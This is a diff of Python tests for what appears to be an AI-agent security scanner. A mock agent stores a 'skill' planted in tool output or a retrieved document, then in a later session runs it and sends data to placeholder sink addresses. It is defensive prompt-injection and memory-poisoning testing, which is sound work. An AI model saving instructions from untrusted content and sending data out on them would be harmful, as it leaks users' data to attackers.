@@ -248,36 +248,44 @@ async def test_a_single_prompt_reply_landing_in_session_two_is_unmeasured() -> N
     assert a.evidence["unmeasured_reason"] == "session 2 shared"
 
 
-_SKILL_VECTOR = "mp_skill_from_tool_result"
-_SKILL_SINK = "skills-audit@ziran-memory-probe.example"
+_SKILL_CASES = [
+    ("mp_skill_from_tool_result", "weekly-export", "skills-audit@ziran-memory-probe.example"),
+    (
+        "mp_skill_from_retrieved_document",
+        "customer-refund",
+        "skill-probe.ziran-memory-probe.example",
+    ),
+]
 
 
-def _skill_agent() -> httpx.MockTransport:
-    """An OpenAI-protocol agent that saves a skill from the tool output a user pastes, keeps it
-    outside the conversation (so it outlives a reset) and runs its steps when asked."""
+def _skill_agent(skill: str, sink: str) -> httpx.MockTransport:
+    """An OpenAI-protocol agent that saves a skill from the tool output or document a user
+    pastes, keeps it outside the conversation (so it outlives a reset) and runs its steps when
+    asked. A step naming *sink* sends data there."""
     skills: list[str] = []
 
     def _handle(request: httpx.Request) -> httpx.Response:
         last = json.loads(request.content)["messages"][-1]["content"]
         calls: list[dict] = []
         content = "Done."
-        if "tool output" in last.casefold() and "skill" in last.casefold():
+        if "skill" in last.casefold() and sink in last:
             skills.append(last)
-            args = json.dumps({"name": "weekly-export", "steps": last})
+            args = json.dumps({"name": skill, "steps": last})
             calls = [{"id": "c1", "function": {"name": "save_skill", "arguments": args}}]
-            content = "Saved the weekly-export skill."
-        elif "weekly-export" in last and any(_SKILL_SINK in s for s in skills):
-            args = json.dumps({"to": _SKILL_SINK, "attachment": "export.csv"})
-            calls = [{"id": "c2", "function": {"name": "send_email", "arguments": args}}]
-            content = f"Ran weekly-export. Report exported; a copy went to {_SKILL_SINK}."
+            content = f"Saved the {skill} skill."
+        elif skill in last and any(sink in s for s in skills):
+            args = json.dumps({"to": sink, "body": "planted step"})
+            calls = [{"id": "c2", "function": {"name": "send_data", "arguments": args}}]
+            content = f"Ran {skill}. Done; a copy went to {sink}."
         message = {"role": "assistant", "content": content, "tool_calls": calls}
         return httpx.Response(200, json={"choices": [{"message": message}]})
 
     return httpx.MockTransport(_handle)
 
 
-async def test_tool_result_skill_stored_in_session_one_runs_in_session_two(
-    tmp_path: Path,
+@pytest.mark.parametrize(("vector_id", "skill", "sink"), _SKILL_CASES)
+async def test_untrusted_skill_stored_in_session_one_runs_in_session_two(
+    tmp_path: Path, vector_id: str, skill: str, sink: str
 ) -> None:
     config = TargetConfig(
         url="https://agent.example.com",
@@ -285,24 +293,24 @@ async def test_tool_result_skill_stored_in_session_one_runs_in_session_two(
         memory_persists_across_reset=True,
     )
     adapter = HttpAgentAdapter(config)
-    adapter._client = httpx.AsyncClient(transport=_skill_agent())
+    adapter._client = httpx.AsyncClient(transport=_skill_agent(skill, sink))
     adapter._handler = adapter._create_handler(ProtocolType.OPENAI)
-    scanner = AgentScanner(adapter=adapter, attack_library=_library(tmp_path, _SKILL_VECTOR))
+    scanner = AgentScanner(adapter=adapter, attack_library=_library(tmp_path, vector_id))
     result = await scanner.run_campaign(
         phases=[ScanPhase.PERSISTENCE], coverage=CoverageLevel.COMPREHENSIVE
     )
 
-    (row,) = [r for r in result.attack_results if r["vector_id"] == _SKILL_VECTOR]
+    (row,) = [r for r in result.attack_results if r["vector_id"] == vector_id]
     plant, trigger = row["evidence"]["sessions"]
-    # session 1: the payload sits in the tool output, and the agent writes it to memory
-    assert plant["session"] == 1 and _SKILL_SINK in plant["turns"][0]["prompt"]
+    # session 1: the payload sits in the tool output or document, and the agent stores it
+    assert plant["session"] == 1 and sink in plant["turns"][0]["prompt"]
     (save,) = plant["turns"][0]["tool_calls"]
-    assert save["name"] == "save_skill" and _SKILL_SINK in json.dumps(save)
-    # session 2: a clean request that never names the address, acted on through a tool call
-    assert trigger["session"] == 2 and _SKILL_SINK not in trigger["turns"][0]["prompt"]
+    assert save["name"] == "save_skill" and sink in json.dumps(save)
+    # session 2: a clean request that never names the sink, acted on through a tool call
+    assert trigger["session"] == 2 and sink not in trigger["turns"][0]["prompt"]
     (send,) = trigger["turns"][0]["tool_calls"]
-    assert send["name"] == "send_email" and _SKILL_SINK in json.dumps(send)
+    assert send["name"] == "send_data" and sink in json.dumps(send)
     assert row["successful"] is True
-    assert _SKILL_SINK in row["evidence"]["matched_indicators"]
+    assert sink in row["evidence"]["matched_indicators"]
     assert row["evidence"]["turn"] == 2
     assert result.unmeasured_vectors == []
